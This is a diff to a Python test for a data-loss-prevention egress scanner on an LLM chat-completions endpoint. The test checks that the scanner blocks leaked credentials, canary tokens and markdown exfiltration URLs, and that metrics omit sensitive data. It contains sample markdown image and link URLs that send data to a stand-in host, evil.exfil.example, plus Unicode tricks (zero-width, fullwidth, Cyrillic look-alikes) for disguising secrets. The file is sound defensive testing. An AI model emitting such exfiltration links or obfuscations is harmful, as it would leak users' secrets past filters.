@@ -1799,9 +1799,22 @@ def test_sse_egress_blocks_canary_secret_and_markdown_exfil_url() -> None:
     exfil_img_url = "https://evil.exfil.example/pixel.png?leak=topsecret"
     exfil_link_url = "https://evil.exfil.example/collect?data=credential"
     allowed_img_url = "https://cdn.arkhe.gov.br/logo.png"
+    obfuscated_secret_zwsp = "AK\u200bIA\u2800IOSF\u3164ODNN7EXAMPLE"
+    obfuscated_secret_fullwidth = (
+        "\uff21\uff2b\uff29\uff21\uff29\uff2f\uff33\uff26\uff2f\uff24"
+        "\uff2e\uff2e\uff17\uff25\uff38\uff21\uff2d\uff30\uff2c\uff25"
+    )
+    obfuscated_secret_cyrillic = "\u0410\u041a\u0406\u0410IOSFODNN7EXAMPLE"
     obfuscated_secret = "\u0410KI\u200bAIOSFODNN7EXAMPLE"
+    obfuscated_canary_cyrillic = (
+        "\u0410R\u041a\u041d\u0415\u200b_\u0421\u0410N\u0410RY\u2800_SSE\u3164_9911"
+    )
     obfuscated_canary = "\u0410RKHE\u2800_CANARY\u3164_SSE_9911"
-    obfuscated_custom_canary = "\uff28\uff2f\uff2e\uff25\uff39\uff30\uff2f\uff34\uff3fSSE\u2060_TOKEN\u00ad_42"
+    obfuscated_custom_canary_cyrillic = "H\u041eNEY\u0420\u041eT\u200b_SSE\u3164_TOKEN_42"
+    obfuscated_custom_canary = (
+        "\uff28\uff2f\uff2e\uff25\uff39\uff30\uff2f\uff34\uff3fSSE\u2060_TOKEN\u00ad_42"
+    )
+    obfuscated_exfil_img_url = "https\u200b://evil\u2800.exfil.example/pixel.png?leak=topsecret"
     obfuscated_exfil_img = "\uff01\uff3bpixel\uff3d\uff08https://\u0435vil\u200b.exfil.example/pixel.png?leak=topsecret\uff09"
     obfuscated_exfil_link = "[relatorio](https://evil\u2800.exfil.example/collect?data=credential)"
     spoofed_allowlist_img = "![logo](https://cdn.\u0430rkhe.gov.br/logo.png)"
@@ -1810,8 +1823,20 @@ def test_sse_egress_blocks_canary_secret_and_markdown_exfil_url() -> None:
         body = json.loads(request.content.decode("utf-8"))
         if request.url.path == "/v1/chat/completions":
             prompt = body["messages"][0]["content"]
-            if "case:secret_unicode" in prompt:
+            if "case:secret_zwsp" in prompt:
+                tokens = ["Chave ofuscada: ", obfuscated_secret_zwsp, " fim."]
+            elif "case:secret_fullwidth" in prompt:
+                tokens = ["Chave fullwidth: ", obfuscated_secret_fullwidth, " fim."]
+            elif "case:secret_cyrillic" in prompt:
+                tokens = ["Chave cirilica: ", obfuscated_secret_cyrillic, " fim."]
+            elif "case:secret_unicode" in prompt:
                 tokens = ["Chave vazada: ", obfuscated_secret, " fim."]
+            elif "case:canary_cyrillic" in prompt:
+                tokens = ["Marcador ", obfuscated_canary_cyrillic, " interno."]
+            elif "case:custom_canary_cyrillic" in prompt:
+                tokens = ["Token ", obfuscated_custom_canary_cyrillic, " reservado."]
+            elif "case:markdown_img_url_unicode" in prompt:
+                tokens = ["Veja ", f"![pixel]({obfuscated_exfil_img_url})", "."]
             elif "case:secret" in prompt:
                 tokens = ["Chave vazada: ", secret_value, " fim."]
             elif "case:canary_unicode" in prompt:
@@ -1904,6 +1929,36 @@ def test_sse_egress_blocks_canary_secret_and_markdown_exfil_url() -> None:
                     DlpViolationReason.MARKDOWN_EXFIL_URL,
                 ),
                 ("case:markdown_link", exfil_link_url, DlpViolationReason.MARKDOWN_EXFIL_URL),
+                (
+                    "case:secret_zwsp",
+                    obfuscated_secret_zwsp,
+                    DlpViolationReason.CREDENTIAL_DETECTED,
+                ),
+                (
+                    "case:secret_fullwidth",
+                    obfuscated_secret_fullwidth,
+                    DlpViolationReason.CREDENTIAL_DETECTED,
+                ),
+                (
+                    "case:secret_cyrillic",
+                    obfuscated_secret_cyrillic,
+                    DlpViolationReason.CREDENTIAL_DETECTED,
+                ),
+                (
+                    "case:canary_cyrillic",
+                    obfuscated_canary_cyrillic,
+                    DlpViolationReason.CANARY_TOKEN_DETECTED,
+                ),
+                (
+                    "case:custom_canary_cyrillic",
+                    obfuscated_custom_canary_cyrillic,
+                    DlpViolationReason.CANARY_TOKEN_DETECTED,
+                ),
+                (
+                    "case:markdown_img_url_unicode",
+                    obfuscated_exfil_img_url,
+                    DlpViolationReason.MARKDOWN_EXFIL_URL,
+                ),
                 (
                     "case:markdown_link_unicode",
                     obfuscated_exfil_link,
@@ -2024,6 +2079,72 @@ def test_sse_egress_blocks_canary_secret_and_markdown_exfil_url() -> None:
             stale_decision = scanner.verify_r0_receipt(stale_r0, tenant_id="tenant-sec")
             assert stale_decision.allowed is False
             assert stale_decision.reason is DlpViolationReason.DUAL_EPOCH_MISMATCH
+
+            # 5) Endpoint GET /metrics exporta arkhe_serving_egress_dlp_blocks_total{reason,tripwire} sem PII.
+            metrics_resp = await client.get("/metrics")
+            assert metrics_resp.status_code == 200
+            metrics_body = metrics_resp.text
+            expected_canary_blocks = (
+                sum(
+                    1
+                    for _, _, reason in blocked_cases
+                    if reason is DlpViolationReason.CANARY_TOKEN_DETECTED
+                )
+                * 2
+            )
+            expected_credential_blocks = (
+                sum(
+                    1
+                    for _, _, reason in blocked_cases
+                    if reason is DlpViolationReason.CREDENTIAL_DETECTED
+                )
+                * 2
+            )
+            expected_markdown_blocks = (
+                sum(
+                    1
+                    for _, _, reason in blocked_cases
+                    if reason is DlpViolationReason.MARKDOWN_EXFIL_URL
+                )
+                * 2
+            )
+            assert (
+                f'arkhe_serving_egress_dlp_blocks_total{{reason="canary_token_detected",tripwire="TW4"}} {expected_canary_blocks}'
+                in metrics_body
+            )
+            assert (
+                f'arkhe_serving_egress_dlp_blocks_total{{reason="credential_detected",tripwire="TW4"}} {expected_credential_blocks}'
+                in metrics_body
+            )
+            assert (
+                f'arkhe_serving_egress_dlp_blocks_total{{reason="markdown_exfil_url",tripwire="TW4"}} {expected_markdown_blocks}'
+                in metrics_body
+            )
+            assert (
+                'arkhe_serving_egress_dlp_blocks_total{reason="receipt_chain_invalid",tripwire="TW5"} 1'
+                in metrics_body
+            )
+            assert (
+                'arkhe_serving_egress_dlp_blocks_total{reason="dual_epoch_mismatch",tripwire="TW5"} 1'
+                in metrics_body
+            )
+            dlp_lines = [
+                line
+                for line in metrics_body.splitlines()
+                if line.startswith("arkhe_serving_egress_dlp_blocks_total{")
+            ]
+            assert len(dlp_lines) == 5
+            for line in dlp_lines:
+                assert "tenant_id=" not in line
+                assert "tenant-sec" not in line
+            for leaked in (
+                secret_value,
+                canary_value,
+                custom_canary,
+                exfil_img_url,
+                exfil_link_url,
+            ):
+                assert leaked not in metrics_body
 
         await mock_client.aclose()
 
